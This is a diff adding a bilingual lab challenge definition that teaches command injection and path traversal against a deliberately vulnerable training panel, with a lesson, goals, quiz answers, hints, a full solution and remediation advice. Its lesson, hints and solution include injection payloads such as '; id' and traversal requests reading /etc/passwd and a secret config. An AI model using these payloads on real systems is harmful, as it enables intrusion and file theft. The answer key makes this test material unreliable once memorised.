@@ -1,0 +1,164 @@
+id: w02-cmdi
+path: web
+area: web
+level: medio
+score: 5
+order: 2
+tags: [command-injection, rce, path-traversal, lfi, curl]
+guides: [web-recon, linux-base, report]
+cwes: [78, 22, 23]
+title: {it: "W02 · Command injection e path traversal", en: "W02 · Command injection and path traversal"}
+summary:
+  it: "Un pannello di diagnostica passa l'input a una shell e un visualizzatore apre file senza controlli: esecuzione di comandi e lettura di file arbitrari."
+  en: "A diagnostics panel passes input to a shell and a file viewer opens files with no checks: command execution and arbitrary file read."
+lesson:
+  it: |
+    ## Command injection (CWE-78)
+    Quando un programma costruisce un comando di shell incollando l'input dell'utente, i caratteri che la
+    shell interpreta come **separatori** permettono di aggiungere comandi propri:
+    - `;` esegue il comando successivo; `&&` lo esegue se il primo riesce; `|` manda l'output a un altro;
+    - `$(...)` e backtick eseguono un comando e ne inseriscono l'output.
+
+    Esempio: se il campo diventa `ping -c1 INPUT`, scrivendo `127.0.0.1; id` la shell esegue **anche** `id`.
+
+    ## Path traversal / LFI (CWE-22)
+    Quando un'applicazione apre un file componendo `cartella + nome` senza verificare il risultato,
+    `../` risale di una cartella. Con abbastanza `../` si esce dalla cartella prevista e si leggono file
+    di sistema:
+    ```
+    /view?p=../../../../etc/passwd
+    ```
+
+    ## Da terminale
+    ```
+    curl -G --data-urlencode "host=127.0.0.1; id" http://10.66.22.10/ping
+    curl -G --data-urlencode "p=../../../../etc/passwd" http://10.66.22.10/view
+    ```
+    `--data-urlencode` codifica spazi, `;` e `/` così arrivano intatti al server.
+  en: |
+    ## Command injection (CWE-78)
+    When a program builds a shell command by pasting user input into it, the characters the shell reads as
+    **separators** let you append your own commands:
+    - `;` runs the next command; `&&` runs it if the first succeeds; `|` pipes the output to another;
+    - `$(...)` and backticks run a command and insert its output.
+
+    Example: if the field becomes `ping -c1 INPUT`, typing `127.0.0.1; id` makes the shell run `id` **too**.
+
+    ## Path traversal / LFI (CWE-22)
+    When an application opens a file by composing `folder + name` without checking the result, `../` steps
+    up one folder. With enough `../` you leave the intended folder and read system files:
+    ```
+    /view?p=../../../../etc/passwd
+    ```
+
+    ## From the terminal
+    ```
+    curl -G --data-urlencode "host=127.0.0.1; id" http://10.66.22.10/ping
+    curl -G --data-urlencode "p=../../../../etc/passwd" http://10.66.22.10/view
+    ```
+    `--data-urlencode` encodes spaces, `;` and `/` so they reach the server intact.
+briefing:
+  it: |
+    Il pannello interno *NetTools* è esposto per errore su **http://10.66.22.10/**. Ha due funzioni: un
+    "ping" di un host e un visualizzatore delle pagine di aiuto.
+
+    Obiettivi:
+    1. ottieni l'**esecuzione di comandi** sul server e leggi il file `/app/data/rce.txt`;
+    2. usa il visualizzatore per **leggere un file fuori dalla cartella delle pagine**: la configurazione
+       del servizio in `/srv/config/secret.conf`;
+    3. come prova dell'esecuzione comandi, riporta **con quale utente** gira il servizio web.
+  en: |
+    The internal *NetTools* panel is exposed by mistake at **http://10.66.22.10/**. It has two functions: a
+    host "ping" and a help-page viewer.
+
+    Goals:
+    1. get **command execution** on the server and read the file `/app/data/rce.txt`;
+    2. use the viewer to **read a file outside the pages folder**: the service configuration in
+       `/srv/config/secret.conf`;
+    3. as proof of command execution, report **which user** the web service runs as.
+networks:
+  - {name: lan, subnet: 10.66.22.0/24, attacker: true}
+hosts:
+  - {name: nettools, build: app, hostname: nettools, ips: {lan: 10.66.22.10}, mem_mb: 48, cpus: 0.5}
+flags:
+  - {id: rce, title: {it: "Esecuzione comandi", en: "Command execution"}, points: 35, host: nettools, path: /app/data/rce.txt, owner: "web:web", mode: "0600"}
+  - {id: lfi, title: {it: "Lettura file arbitrari", en: "Arbitrary file read"}, points: 30, host: nettools, path: /srv/config/secret.conf, owner: "web:web", mode: "0640"}
+questions:
+  - {id: user, points: 5, prompt: {it: "Con quale utente gira il servizio web?", en: "Which user runs the web service?"}, answers: ["web"]}
+  - {id: sep, points: 5, prompt: {it: "Quale carattere, nel campo host, permette di aggiungere un secondo comando?", en: "Which character in the host field lets you append a second command?"}, answers: [";", "punto e virgola", "semicolon", "&&", "|", "$()"]}
+  - {id: traversal, points: 10, prompt: {it: "Quale sequenza nel parametro p fa risalire di una cartella?", en: "Which sequence in the p parameter steps up one folder?"}, answers: ["../", "..", "re:\\.\\./?"]}
+hints:
+  - {cost: 3, text: {it: "Nel campo host prova `127.0.0.1; id`. Dal terminale: `curl -G --data-urlencode 'host=127.0.0.1; id' http://10.66.22.10/ping`.", en: "In the host field try `127.0.0.1; id`. From the terminal: `curl -G --data-urlencode 'host=127.0.0.1; id' http://10.66.22.10/ping`."}}
+  - {cost: 5, text: {it: "Per la flag RCE: `host=127.0.0.1; cat /app/data/rce.txt`. Per capire dove sei: `; pwd` e `; ls -la /app`.", en: "For the RCE flag: `host=127.0.0.1; cat /app/data/rce.txt`. To see where you are: `; pwd` and `; ls -la /app`."}}
+  - {cost: 5, text: {it: "Il visualizzatore apre /app/pages + nome. Risali con `/view?p=../../srv/config/secret.conf` (prova anche più `../`).", en: "The viewer opens /app/pages + name. Step up with `/view?p=../../srv/config/secret.conf` (try more `../` too)."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.22.10          # solo porta 80
+    curl -s http://10.66.22.10/   # due funzioni: /ping e /view
+    ```
+
+    ## 2. Command injection
+    La pagina `/ping` esegue `ping -c 1 -W 1 <host>`. Il campo host finisce in una shell senza controlli:
+    ```
+    curl -s -G --data-urlencode "host=127.0.0.1; id" http://10.66.22.10/ping
+    ```
+    Nell'output compare `uid=... (web)`: l'esecuzione di comandi funziona e il servizio gira come **web**
+    (terza domanda). Ora leggi la flag:
+    ```
+    curl -s -G --data-urlencode "host=127.0.0.1; cat /app/data/rce.txt" http://10.66.22.10/ping
+    ```
+    Suggerimenti utili: `; pwd`, `; ls -la /app /app/data`, `; sed -n 1,40p /app/server.py` per capire
+    com'è fatto il servizio.
+
+    ## 3. Path traversal / LFI
+    `/view` apre `/app/pages/` + il nome che passi. Con `../` esci dalla cartella:
+    ```
+    curl -s -G --data-urlencode "p=../../../../etc/passwd" http://10.66.22.10/view   # prova classica
+    curl -s -G --data-urlencode "p=../../srv/config/secret.conf" http://10.66.22.10/view
+    ```
+    La seconda mostra la flag `lfi`. La pagina di aiuto (`/view?p=aiuto.txt`) suggerisce che la
+    configurazione del servizio è "nel solito posto": è `/srv/config/secret.conf`.
+
+    ## 4. Nel report
+    Due vulnerabilità distinte, entrambe gravi:
+    - **Command injection** (CWE-78): input passato a `/bin/sh -c`. Rimedio: non usare la shell; passare
+      gli argomenti come lista (`subprocess.run(["ping","-c","1",host])`) e validare l'host.
+    - **Path traversal** (CWE-22): nome file concatenato alla cartella. Rimedio: consentire solo un elenco
+      di nomi noti, oppure risolvere il percorso con `realpath` e verificare che resti dentro `/app/pages`.
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.22.10          # port 80 only
+    curl -s http://10.66.22.10/   # two functions: /ping and /view
+    ```
+
+    ## 2. Command injection
+    The `/ping` page runs `ping -c 1 -W 1 <host>`. The host field ends up in a shell with no checks:
+    ```
+    curl -s -G --data-urlencode "host=127.0.0.1; id" http://10.66.22.10/ping
+    ```
+    The output shows `uid=... (web)`: command execution works and the service runs as **web** (third
+    question). Now read the flag:
+    ```
+    curl -s -G --data-urlencode "host=127.0.0.1; cat /app/data/rce.txt" http://10.66.22.10/ping
+    ```
+    Handy probes: `; pwd`, `; ls -la /app /app/data`, `; sed -n 1,40p /app/server.py` to understand the
+    service.
+
+    ## 3. Path traversal / LFI
+    `/view` opens `/app/pages/` + the name you pass. With `../` you leave the folder:
+    ```
+    curl -s -G --data-urlencode "p=../../../../etc/passwd" http://10.66.22.10/view   # classic test
+    curl -s -G --data-urlencode "p=../../srv/config/secret.conf" http://10.66.22.10/view
+    ```
+    The second one shows the `lfi` flag. The help page (`/view?p=aiuto.txt`) hints that the service
+    configuration is "in the usual place": it is `/srv/config/secret.conf`.
+
+    ## 4. In the report
+    Two distinct, both serious findings:
+    - **Command injection** (CWE-78): input passed to `/bin/sh -c`. Fix: do not use a shell; pass arguments
+      as a list (`subprocess.run(["ping","-c","1",host])`) and validate the host.
+    - **Path traversal** (CWE-22): file name concatenated to the folder. Fix: allow only a list of known
+      names, or resolve the path with `realpath` and check it stays inside `/app/pages`.
